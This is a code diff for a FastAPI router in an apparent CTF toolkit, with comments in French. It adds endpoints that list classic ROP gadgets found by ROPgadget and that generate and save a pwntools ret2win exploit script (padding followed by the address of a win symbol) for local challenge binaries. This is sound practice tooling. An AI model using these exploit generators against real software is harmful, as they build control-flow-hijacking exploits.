@@ -4,6 +4,8 @@ De Bruijn pour trouver un offset de débordement sans quitter le navigateur.
 """
 from __future__ import annotations
 
+import re
+
 from fastapi import APIRouter, HTTPException
 from pydantic import BaseModel
 
@@ -19,6 +21,40 @@ def _resolve(ctf, cat, chall, relpath):
         return core.resolve_in_challenge(ctf, cat, chall, "files", relpath)
     except ValueError as e:
         raise HTTPException(400, str(e))
+
+
+def _find_symbol_address(path, symbol: str) -> int | None:
+    """Adresse (ou offset si PIE) d'un symbole via nm — ne fonctionne que si
+    le binaire n'est pas stripped."""
+    if not tool_available("nm"):
+        return None
+    r = run_cmd(["nm", str(path)], timeout=20)
+    if not r.ok:
+        return None
+    for line in r.stdout.splitlines():
+        parts = line.split()
+        if len(parts) >= 3 and parts[-1] == symbol:
+            try:
+                return int(parts[0], 16)
+            except ValueError:
+                continue
+    return None
+
+
+# Gadgets ROP classiques utiles pour construire une chaîne d'appel (System V
+# x86-64 : rdi, rsi, rdx, rcx, r8, r9) à la main ou pour un ret2libc.
+USEFUL_GADGET_PATTERNS = [
+    ("pop rdi ; ret", r"^pop rdi ; ret$"),
+    ("pop rsi ; ret", r"^pop rsi ; ret$"),
+    ("pop rsi ; pop r15 ; ret", r"^pop rsi ; pop r15 ; ret$"),
+    ("pop rdx ; ret", r"^pop rdx ; ret$"),
+    ("pop rdx ; pop r12 ; ret", r"^pop rdx ; pop r12 ; ret$"),
+    ("pop rax ; ret", r"^pop rax ; ret$"),
+    ("pop rcx ; ret", r"^pop rcx ; ret$"),
+    ("syscall", r"^syscall$"),
+    ("leave ; ret", r"^leave ; ret$"),
+    ("ret", r"^ret$"),
+]
 
 
 @router.post("/{ctf}/{cat}/{chall}/checksec")
@@ -122,6 +158,79 @@ def cyclic(body: CyclicBody):
         raise HTTPException(400, "longueur invalide")
     pattern = binary_tools.cyclic(body.length)
     return {"pattern": pattern, "hex": pattern.encode().hex()}
+
+
+@router.post("/{ctf}/{cat}/{chall}/useful-gadgets")
+def useful_gadgets(ctf: str, cat: str, chall: str, relpath: str):
+    """Repère dans la sortie ROPgadget les gadgets classiques (pop reg ; ret,
+    syscall...) nécessaires pour monter une chaîne ret2libc/ret2syscall à la
+    main — plus rapide que de grep soi-même des milliers de lignes."""
+    src = _resolve(ctf, cat, chall, relpath)
+    if not tool_available("ROPgadget"):
+        raise HTTPException(409, "ROPgadget non installé")
+    r = run_cmd(["ROPgadget", "--binary", str(src)], timeout=60)
+    if not r.ok:
+        raise HTTPException(400, r.stderr or "ROPgadget a échoué")
+    found: dict[str, str] = {}
+    for line in r.stdout.splitlines():
+        if " : " not in line:
+            continue
+        addr, instr = line.split(" : ", 1)
+        instr = instr.strip()
+        for label, pattern in USEFUL_GADGET_PATTERNS:
+            if label not in found and re.match(pattern, instr):
+                found[label] = addr.strip()
+    missing = [label for label, _ in USEFUL_GADGET_PATTERNS if label not in found]
+    return {"found": found, "missing": missing}
+
+
+class Ret2winBody(BaseModel):
+    offset: int
+    win_symbol: str = "win"
+    pie: bool = False
+
+
+@router.post("/{ctf}/{cat}/{chall}/ropchain-ret2win")
+def ropchain_ret2win(ctf: str, cat: str, chall: str, relpath: str, body: Ret2winBody):
+    """Génère un solve.py de chaîne ret2win : trouve l'adresse du symbole
+    cible (ex: `win`) via nm, construit le payload `b"A"*offset + p64(addr)`,
+    et l'enregistre dans loot/ (ne touche jamais au solve.py existant)."""
+    src = _resolve(ctf, cat, chall, relpath)
+    addr = _find_symbol_address(src, body.win_symbol)
+    if addr is None:
+        raise HTTPException(
+            404,
+            f"symbole '{body.win_symbol}' introuvable (binaire stripped ?) — "
+            "cherche l'adresse à la main avec objdump/radare2 (onglet fonctions) "
+            "et construis le payload toi-même : b'A'*offset + p64(adresse)",
+        )
+    pie_note = (
+        "\n# PIE actif : WIN est un OFFSET depuis la base du binaire, pas une "
+        "adresse absolue -- il faut d'abord fuiter/connaître la base (ex: via "
+        "une adresse de retour divulguée) et l'ajouter à exe.address.\n"
+        if body.pie else ""
+    )
+    win_expr = f"{hex(addr)} + exe.address" if body.pie else hex(addr)
+    snippet = f'''#!/usr/bin/env python3
+# Chaine ret2win generee par CTF Toolkit -- offset={body.offset}, cible={body.win_symbol}@{hex(addr)}
+from pwn import *
+
+exe = ELF('./files/{src.name}')
+context.binary = exe
+OFFSET = {body.offset}
+{pie_note}WIN = {win_expr}
+
+payload = b"A" * OFFSET + p64(WIN)
+
+io = exe.process()
+io.sendline(payload)
+io.interactive()
+'''
+    loot = core.challenge_dir(ctf, cat, chall) / "loot"
+    loot.mkdir(exist_ok=True)
+    out_path = loot / f"ropchain_ret2win_{body.win_symbol}.py"
+    out_path.write_text(snippet)
+    return {"win_address": hex(addr), "snippet": snippet, "saved_to": f"loot/{out_path.name}"}
 
 
 class CyclicFindBody(BaseModel):
